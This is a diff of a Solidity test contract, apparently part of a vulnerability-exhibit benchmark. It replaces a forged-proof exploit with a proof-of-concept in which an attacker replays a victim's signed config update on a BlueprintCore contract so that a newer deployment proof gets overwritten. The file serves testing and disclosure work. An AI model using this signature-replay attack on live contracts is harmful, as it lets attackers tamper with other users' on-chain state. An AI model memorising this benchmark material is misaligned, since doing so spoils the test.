@@ -4,90 +4,79 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_112_L06_r1 is ExhibitHarness {
-    address internal alice;
-    address internal bob;
-    bytes32 internal proj;
-    bytes32 internal req;
+    uint256 private constant ALICE_PK = 0xA11CE;
+    string private constant CONFIG = "config1";
+    string private constant SERVER = "app.crestal.network";
 
-    string internal constant PROPOSAL = "proposal";
-    string internal constant SERVER = "app.crestal.network";
-    string internal constant CFG1 = "cfg1";
-    string internal constant CFG2 = "cfg2";
+    address private alice;
+    address private bob;
+    bytes32 private projId;
+    bytes32 private reqId;
 
     function exploit() internal override {
+        alice = vm.addr(ALICE_PK);
+        bob = address(0xB0B);
+
+        _victim(alice);
+        _attacker(bob);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
+
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
 
-        alice = vm.addr(0xA11CE);
-        bob = address(0xB0B);
-        proj = bytes32(uint256(0x1234));
-
-        _setupPayment();
-        _fundAlice();
-        req = _createAgent();
-        _workerPickup();
-        _aliceUpdate(CFG1);
-        _aliceUpdate(CFG2);
-        _workerProof();
-        _replayFirstUpdate();
-
-        bytes memory data = abi.encodeCall(
-            BlueprintCore.submitProofOfDeployment,
-            (proj, req, "forged-proof")
-        );
-        vm.prank(bob);
-        bool ok = _bypass("nonWorkerSubmitProof", address(blueprint), data);
-        assertTrue(ok, "Bob could not submit proof");
+        _setup();
+        bytes memory sig = _signConfig();
+        _attack(sig);
     }
 
-    function _setupPayment() private {
+    function _setup() private {
+        // Normal protocol configuration: enable token, zero cost for updates.
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 10);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 10);
-    }
+        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
 
-    function _fundAlice() private {
-        mockToken.mint(alice, 1000);
+        projId = keccak256("proj");
         vm.prank(alice);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createAgent() private returns (bytes32 requestID) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(proj, PROPOSAL, SERVER);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-        requestID = blueprint.createAgentWithTokenWithSig(
-            proj, PROPOSAL, address(0), SERVER, address(mockToken), sig
+        reqId = blueprint.createAgentWithToken(
+            projId, "proposal", address(0), "server", address(mockToken)
         );
+
+        vm.startPrank(workerAddress);
+        blueprint.submitDeploymentRequest(projId, reqId);
+        blueprint.submitProofOfDeployment(projId, reqId, "proof1");
+        vm.stopPrank();
     }
 
-    function _workerPickup() private {
-        vm.prank(workerAddress);
-        blueprint.submitDeploymentRequest(proj, req);
+    function _signConfig() private view returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projId, CONFIG, SERVER);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(ALICE_PK, digest);
+        return abi.encodePacked(r, s, v);
     }
 
-    function _aliceUpdate(string memory cfg) private {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(proj, cfg, SERVER);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-        vm.prank(alice);
-        blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), proj, req, cfg, sig
-        );
-    }
-
-    function _workerProof() private {
-        vm.prank(workerAddress);
-        blueprint.submitProofOfDeployment(proj, req, "proof1");
-    }
-
-    function _replayFirstUpdate() private {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(proj, CFG1, SERVER);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
+    function _attack(bytes memory sig) private {
+        // Bob applies Alice's signed config, resetting GeneratedProof -> Pickup.
         vm.prank(bob);
         blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), proj, req, CFG1, sig
+            address(mockToken), projId, reqId, CONFIG, sig
         );
+
+        // Worker submits a new proof.
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(projId, reqId, "proof2");
+        assertEq(blueprint.getDeploymentProof(reqId), "proof2");
+
+        // Bob replays the exact same signature, resetting status again.
+        vm.prank(bob);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), projId, reqId, CONFIG, sig
+        );
+
+        // Worker can now overwrite proof2 with the old proof1.
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(projId, reqId, "proof1");
+
+        // Harmful outcome: the old proof has replaced the newer proof.
+        assertEq(blueprint.getDeploymentProof(reqId), "proof1");
     }
 }
